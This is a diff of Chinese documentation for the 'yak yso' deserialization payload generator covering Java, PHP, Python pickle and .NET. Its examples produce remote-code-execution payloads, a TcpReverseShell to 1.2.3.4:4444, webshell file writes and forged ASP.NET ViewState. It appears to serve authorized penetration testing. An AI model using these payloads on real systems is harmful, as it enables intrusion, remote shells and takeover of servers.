@@ -1,40 +1,68 @@
 # 反序列化载荷生成（yso / php / python / dotnet）
 
 > 覆盖 Java、PHP、Python、.NET 四类反序列化载荷生成。
-> 本文档对应 `common/yso`、`common/gadget/{php,pickle,dotnet}`（`pickle` 包对外以 `python` 命名空间暴露） 与 `yak yso` 子命令。
+> 本文档对应 `common/yso`、`common/gadget/{php,pickle,dotnet}` 与 `yak yso` 子命令。
+>
+> 本阶段（PR #5640 工程化重构）统一了各语言 Provider 契约与 CLI 子命令，
+> **Yak 脚本引擎的 `php` / `python` / `dotnet` 顶层命名空间导出暂未启用**，将在下阶段单独合入。
 
 ## 1. 快速开始
 
 ```bat
-:: 不带参数：显示用法总览 + Java 链列表（等价于 --list 的 Java 部分）
+:: 不带参数：显示子命令总览 + Java 链列表
 yak yso
 
-:: 列出某语言支持的全部链与参数签名
-yak yso --list                       :: Java
-yak yso --lang php --list
-yak yso --lang python --list
-yak yso --lang dotnet --list
+:: 列出某语言支持的全部链/函数与参数签名
+yak yso java --list
+yak yso php --list
+yak yso python --list
+yak yso dotnet --list
 
-:: 生成 payload：-b 输出 base64，-o 输出原始字节
-yak yso -b  CommonsCollections6 raw_cmd "cmd:whoami"
-yak yso -o  out.ser CommonsCollections6 raw_cmd "cmd:whoami"
-yak yso --lang php    -o laravel.bin LaravelRCE1 system id
-yak yso --lang python -o pik.bin     CreateOSSystem id
-yak yso --lang dotnet -o dn.bin      CreateTypeConfuseDelegate cmd "/c calc" BinaryFormatter
+:: 生成 payload：默认写 stdout；-b/--format 控制编码，-o 写文件
+yak yso java   -b CommonsCollections6 raw_cmd "cmd:whoami"
+yak yso php    --chain LaravelRCE1 --func system --param id -b
+yak yso python --gadget CreateOSSystem --cmd id --format hex
+yak yso dotnet --gadget CreateTypeConfuseDelegate --program cmd --args "/c calc" --formatter BinaryFormatter
 ```
 
-命令行参数约定：
+### 1.1 子命令
 
-| 位置 | 含义 |
+| 子命令 | 说明 |
 |---|---|
-| `--lang` | `java`（默认）/ `php` / `python`（别名 `pickle`）/ `dotnet` |
-| 第 1 个参数 | gadget 名（Java）或链/函数名（其它语言） |
-| 第 2 个参数 | Java 专用：链函数名，如 `raw_cmd` |
-| 其余参数 | 按函数签名的位置参数（string / int / bool / []byte） |
+| `yak yso java` | Java gadget / 链函数 / 利用类 |
+| `yak yso php` | PHP（phpggc 移植）POP 链 |
+| `yak yso python` | Python pickle（别名 `pickle`） |
+| `yak yso dotnet` | .NET BinaryFormatter / LOS / SOAP / JSON 与 ViewState |
 
-Java 的链参数用 `k:v,k:v` 形式，例如 `"cmd:whoami,position:header"`。
+### 1.2 公共输出选项（各子命令均支持）
 
-## 2. Java（yak yso）
+| 选项 | 说明 |
+|---|---|
+| `-o, --output <file>` | 将**最终输出表示**写入文件，不再向 stdout 写 payload |
+| `-b, --base64` | 等价于 `--format base64` |
+| `--format raw\|base64\|hex` | 输出编码，优先级：`hex` > `base64`/`-b` > `raw` |
+| `--list` | 列出当前语言的链/函数与参数签名 |
+
+payload 数据只写 stdout（或 `-o` 文件）；日志与报错写 stderr。出错返回非 0 退出码。
+
+### 1.3 向后兼容
+
+旧版顶层 Java 调用仍然可用（建议把 flag 放在位置参数之前）：
+
+```bat
+yak yso -b CommonsCollections6 raw_cmd "cmd:whoami"
+yak yso -o out.ser CommonsCollections2 SpringEcho "cmd:whoami,position:header"
+```
+
+旧版 `--lang php|python|pickle|dotnet` 位置参数调用作为隐藏兼容入口保留：
+
+```bat
+yak yso --lang php LaravelRCE1 system id
+```
+
+新代码建议使用子命令形式。
+
+## 2. Java（yak yso java）
 
 - **47 个 gadget**：CommonsCollections 1–11 / 6Lite / K1–K4、CommonsBeanutils 1/2/3（含 `_183`）、
   Jdk7u21、Jdk8u20、Spring1/2、Groovy1、ROME、Vaadin1、JBossInterceptors1、Hibernate1/2、Click1、
@@ -47,105 +75,186 @@ Java 的链参数用 `k:v,k:v` 形式，例如 `"cmd:whoami,position:header"`。
 
 ```bat
 :: 回显
-yak yso -b CommonsCollections2 SpringEcho "cmd:whoami,position:header"
+yak yso java -b CommonsCollections2 SpringEcho "cmd:whoami,position:header"
 :: 反连
-yak yso -b CommonsCollections5 TcpReverseShell "host:1.2.3.4,port:4444"
+yak yso java -b CommonsCollections5 TcpReverseShell "host:1.2.3.4,port:4444"
 :: BCEL 类加载
-yak yso -b CommonsCollections6 bcel "bcel:$$BCEL$$..."
+yak yso java -b CommonsCollections6 bcel "bcel:$$BCEL$$..."
 :: Shiro
-yak yso -b SimplePrincipalCollection raw_cmd "cmd:whoami"
+yak yso java -b SimplePrincipalCollection raw_cmd "cmd:whoami"
 :: Jython（python_code 链）
-yak yso -b Jython python_code "code:import os;os.system('id')"
+yak yso java -b Jython python_code "code:import os;os.system('id')"
 :: GWT：_name 默认随机，可指定
-yak yso -b GWT raw_cmd "cmd:whoami"
-yak yso -b GWT raw_cmd "cmd:whoami,name:abcd"
+yak yso java -b GWT raw_cmd "cmd:whoami"
+yak yso java -b GWT raw_cmd "cmd:whoami,name:abcd"
 ```
 
-## 3. PHP（phpggc 移植，56 条链 + 13 个序列化辅助）
+Java 链参数用 `k:v,k:v` 形式，例如 `"cmd:whoami,position:header"`。也支持
+`yak yso java --gadget GWT --chain raw_cmd --params "cmd:whoami"`。
+
+## 3. PHP（phpggc 移植，56 条链）
 
 | 家族 | 数量 | 链名 |
 |---|---|---|
 | Laravel | 22 | LaravelRCE1..22 |
 | Symfony | 16 | SymfonyRCE1..16 |
-| Monolog | 9 | MonologRCE1..9 |
+| Monolog | 10 | MonologRCE1..9 + MonologFW1 |
 | WordPress | 2 | WordPressRCE1/2 |
 | Magento2 | 2 | Magento2FD1/2 |
 | Doctrine | 2 | DoctrineRCE1/2 |
-| Guzzle | 1 | GuzzleRCE1 |
-| GuzzleInfo | 1 | GuzzleINFO1 |
-| MonologFW | 1 | MonologFW1 |
+| Guzzle | 2 | GuzzleRCE1 / GuzzleINFO1 |
 
-辅助函数（手工拼 payload）：`Object`、`Protected`、`Private`、`Str`、`ArrayOf`、`Ref`、`RefBinding`、
-`Null`、`Enum`、`Float`、`Bool`、`Int`、`Custom`
+`NewProvider().List()` 固定返回 56 项。链名查找忽略大小写与 `/`、`_`、`-`、`.` 分隔符，
+因此 `Laravel/RCE1`、`laravel_rce1`、`LaravelRCE1` 等价。
 
-参数签名分三类，位置传参：
+参数按签名分组：
 
 ```bat
 :: (function, parameter)
-yak yso --lang php LaravelRCE1 system id
-yak yso --lang php MonologRCE6 system id
-yak yso --lang php WordPressRCE1 system id
+yak yso php --chain LaravelRCE1 --func system --param id
+yak yso php Laravel/RCE1 system id
+yak yso php --chain MonologRCE6 --func system --param id
 
 :: (code)
-yak yso --lang php LaravelRCE5 "<?php system('id');?>"
-yak yso --lang php DoctrineRCE1 "system('id')"
+yak yso php --chain LaravelRCE5 --code "<?php system('id');?>"
+yak yso php DoctrineRCE1 "system('id')"
 
 :: (command)
-yak yso --lang php SymfonyRCE1 "id"
+yak yso php --chain SymfonyRCE1 --cmd id
+
+:: 文件写 / 删除（remote-path，MonologFW1 另需 data 与可选 timestamp）
+yak yso php --chain Magento2FD1 --remote-path /var/www/html/x.php
+yak yso php --chain MonologFW1 --remote-path /tmp/x --data hello --timestamp 1700000000
 ```
 
-## 4. Python（pickle 协议，22 个函数）
+`MonologFW1` 与 `SymfonyRCE14` 的 `--timestamp 0`（默认）表示使用当前时间，非 0 时按指定
+Unix 时间戳生成，便于复现。
 
-> 命名空间与 `--lang` 同时接受 `python` 和 `pickle`（别名，实现相同）。推荐用 `python`。
+PHP 的序列化原语（`Object` / `Protected` / `Private` / `Str` / `ArrayOf` / `Ref` / `RefBinding` /
+`Null` / `Enum` / `Float` / `Bool` / `Int` / `Custom`）仍保留为 Go API，但本阶段不再通过
+`php.*` 脚本命名空间平铺导出。
 
-- 预设：`CreateOSSystem(cmd)`、`CreateNTSystem(cmd)`、`CreateExec(code)`、`CreateEval(expr)`、
-  `CreateSubprocessPopen(argv)`
-- 组装：`Call(module, attr, ...args)`、`Method(obj, name, ...args)`、`Build(obj, state)`、`Dump(fragment)`、
-  `Str/Int/Bool/None/TupleOf/ListOf/DictOf`、`Global(module, attr)`、`BinUnicode/ShortBinUnicode/BinBytes/ShortBinBytes`
-- 解析：`Disassemble(bytes)` —— 把任意 pickle 流转成 opcode 列表，用于审阅或调试
+## 4. Python（pickle 协议）
+
+> 子命令名：`python`，别名 `pickle`。
+
+Provider 注册 6 个入口：
+
+| 规范名 | 别名示例 | 参数 |
+|---|---|---|
+| `ossystem` | `os.system`、`CreateOSSystem` | `--cmd` |
+| `ntsystem` | `nt.system`、`CreateNTSystem` | `--cmd` |
+| `exec` | `builtins.exec`、`CreateExec` | `--code` |
+| `eval` | `builtins.eval`、`CreateEval` | `--code` |
+| `subprocess.popen` | `subprocess.Popen`、`CreateSubprocessPopen` | `--arg`（可重复） |
+| `custom` | `call`、`customcall` | `--module`、`--attr`、`--arg`（可重复，逐字保留） |
 
 ```bat
-yak yso --lang python CreateOSSystem id
-yak yso --lang python CreateEval "__import__('os').system('id')"
+yak yso python --gadget CreateOSSystem --cmd id
+yak yso pickle --gadget CreateEval --code "__import__('os').system('id')"
+yak yso python --gadget custom --module os --attr system --arg id
+yak yso python --gadget CreateOSSystem --cmd id --disasm
+yak yso python --gadget subprocess.popen --arg id --arg -a
 ```
 
-## 5. .NET（23 个导出）
+每个 `--arg` 就是一个调用参数，不会被逗号拆分或 trim；参数本身可以包含逗号、空格或空串。
 
-- 序列化格式：`BinaryFormatter`、`LOSFormatter`、`SOAPFormatter`、`SOAPFormatterWithExceptions`
-- Gadget：`CreateTypeConfuseDelegate`、`CreateTextFormattingRunProperties`、`CreateWindowsIdentity`、
-  `CreateClaimsPrincipal`、`CreateObjectDataProvider`、`CreateDataSet`、`CreateDataSetTypeSpoof`、
-  `CreateDataSetXMLDiffGram`（签名多为 `(program, args, formatter)`）
-- 类加载 / 其它：`CreateObjectRef(url, formatter)`、`CreateVeeamCryptoKeyInfo(url, formatter)`、
-  `CreateDLLReflection`、`CreateAxHostStateDLL`
-- ViewState：`CreateViewstatePayload`、`GenerateViewstateHMAC`、`EncryptViewState`、`Protect`、
-  `DeriveKeys`、`FormatLOS`、`ReadGadget`
+`--disasm` 会把生成结果反汇编为可读 opcode 列表（`GLOBAL` / `REDUCE` / `STOP` 等）。
+
+低层 opcode 发射器与 `Fragment` 组合 API（`Str`、`Int`、`TupleOf`、`ListOf`、`DictOf`、
+`Call`、`Method`、`Build`、`Global`、`BinUnicode` 等）仍保留为 Go API；预设函数返回
+`([]byte, error)`。本阶段不再通过 `python.*` / `pickle.*` 脚本命名空间平铺导出。
+
+## 5. .NET
+
+Provider 注册 12 项能力，支持按能力选择 formatter：
+
+| 能力 | 支持的 Formatter |
+|---|---|
+| `TypeConfuseDelegate` | BinaryFormatter, LOSFormatter |
+| `TextFormattingRunProperties` | BinaryFormatter, LOSFormatter, SOAPFormatter |
+| `WindowsIdentity` | BinaryFormatter, LOSFormatter, SOAPFormatter |
+| `ClaimsPrincipal` | BinaryFormatter, LOSFormatter, SOAPFormatter |
+| `ObjectDataProvider` | JSONFormatter |
+| `DataSet` | BinaryFormatter, LOSFormatter, SOAPFormatter, SOAPFormatterWithExceptions |
+| `DataSetTypeSpoof` | BinaryFormatter, LOSFormatter |
+| `DataSetXMLDiffGram` | BinaryFormatter |
+| `ObjectRef` | BinaryFormatter |
+| `VeeamCryptoKeyInfo` | BinaryFormatter |
+| `DLLReflection` | BinaryFormatter, LOSFormatter |
+| `AxHostStateDLL` | BinaryFormatter, LOSFormatter |
+
+`Create<Name>` 旧写法（如 `CreateTypeConfuseDelegate`）作为别名保留。
 
 ```bat
-yak yso --lang dotnet CreateTypeConfuseDelegate cmd "/c calc" BinaryFormatter
-yak yso --lang dotnet CreateTextFormattingRunProperties cmd "/c whoami" BinaryFormatter
-yak yso --lang dotnet CreateObjectRef "http://example/x" BinaryFormatter
+:: 命令执行
+yak yso dotnet --gadget CreateTypeConfuseDelegate --program cmd --args "/c calc" --formatter BinaryFormatter
+:: 旧版位置参数 + formatter 末位
+yak yso dotnet CreateDataSet cmd "/c whoami" SOAPFormatter
+:: JSON.NET
+yak yso dotnet --gadget ObjectDataProvider --program cmd --args "/c calc" --formatter JSONFormatter
+:: 远程 ObjRef
+yak yso dotnet --gadget CreateObjectRef --url "http://example/x" --formatter BinaryFormatter
+:: 从 DLL 文件生成类加载 payload
+yak yso dotnet --gadget CreateDLLReflection --dll-file ./payload.dll --formatter BinaryFormatter
+:: 内联 / 文件形式提供原始数据（DataSetXMLDiffGram 等）
+yak yso dotnet --gadget CreateDataSetXMLDiffGram --data "inner-payload"
+yak yso dotnet --gadget CreateDataSetXMLDiffGram --data-file ./inner.bin
 ```
 
-## 6. 脚本 API
+### ASP.NET ViewState
 
-```yak
-// Java
-raw = yso.ToBytes(yso.GetCommonsCollections6JavaObject('whoami'))
+提供 `--validation-key` 或 `--decryption-key` 时，会先生成内层 payload，再交给
+`gadget.ViewStateWrapper` 包装：
 
-// PHP（返回 []byte）
-b = php.LaravelRCE1('system', 'id')
+```bat
+:: 传统 machineKey MAC 模式（需要 generator）
+yak yso dotnet --gadget CreateTypeConfuseDelegate --program cmd --args "/c calc" \
+  --validation-key <hex> --generator <8位hex>
 
-// pickle（返回 []byte, bool）
-b, ok = python.CreateOSSystem('id')
+:: 现代 Protect 模式（需要 decryption key 与 web path）
+yak yso dotnet --gadget CreateTypeConfuseDelegate --program cmd --args "/c calc" \
+  --validation-key <hex> --decryption-key <hex> --web-path /default.aspx
+```
 
-// .NET（返回 string, bool）
-s, ok = dotnet.CreateTypeConfuseDelegate('cmd', '/c calc', dotnet.BinaryFormatter)
+可选 `--validation-alg sha256|sha1`（默认 sha256，传统 MAC 模式与 Protect 模式均生效）与
+`--encryption-alg aes`。
+
+ViewState 的 `WrapViewState` 返回值本身就是 base64 文本，因此：
+
+- 默认 `raw` 与 `--format base64` / `-b` 都直接输出该 base64 文本并追加换行，不会二次编码；
+- `--format hex` 输出该 base64 文本的 hex 表示；
+- `-o` 写入的也是最终表示。
+
+## 6. Yak 脚本 API（下阶段）
+
+本阶段已从 `common/yak/script_engine.go` 撤回临时的 `php` / `pickle` / `python` / `dotnet`
+顶层命名空间注册，避免抢占通用语言名并控制符号规模。下阶段会按以下原则单独设计接入：
+
+1. 命名空间克制，不抢占 `php` / `python` / `dotnet` 等通用名称，也不注册重复别名；
+2. 以数据驱动的高层入口替代平铺几十个函数；
+3. 必填参数按位置传入，可选修饰项用小驼峰 Option，统一返回 `([]byte, error)`。
+
+Go 侧当前可直接使用：
+
+```go
+p := php.NewProvider()
+payload, err := p.Generate("LaravelRCE1", &gadget.Request{Func: "system", Param: "id"})
+
+p2 := pickle.NewProvider()
+payload2, err := p2.Generate("CreateOSSystem", &gadget.Request{Cmd: "id"})
+ops, err := p2.(gadget.Disassembler).Disassemble(payload2)
+
+p3 := dotnet.NewProvider()
+payload3, err := p3.Generate("CreateTypeConfuseDelegate", &gadget.Request{
+    Program: "cmd", ProgramArg: "/c calc", Formatter: "BinaryFormatter",
+})
 ```
 
 ## 7. 注意事项
 
-1. Java 的 `-b` 会把日志一起打到 stdout/stderr，脚本解析时取以 `rO0AB` 开头的那行；落文件请用 `-o`。
+1. Java 的 `-b` 输出为单行 base64；`-o` 写出的是所选 `--format` 的最终表示。
 2. `name:` 参数目前只对 GWT 生效（默认随机 4 字母，同时替换 class 常量池里的类名）。
 3. `Myfaces1/2` 暂未开放：模板占位符位于 `TC_BLOCKDATA`，需要 yserx 支持 blockdata 收尾标记。
-4. 本目录能力属于攻击载荷生成器，仅限授权环境使用。
+4. PHP/Python/.NET 的生成结果属于攻击载荷，仅限授权环境使用；禁止在本机对自身服务执行。
 5. 第三方代码来源与许可证声明见 `common/gadget/NOTICE.md`（Apache-2.0）。
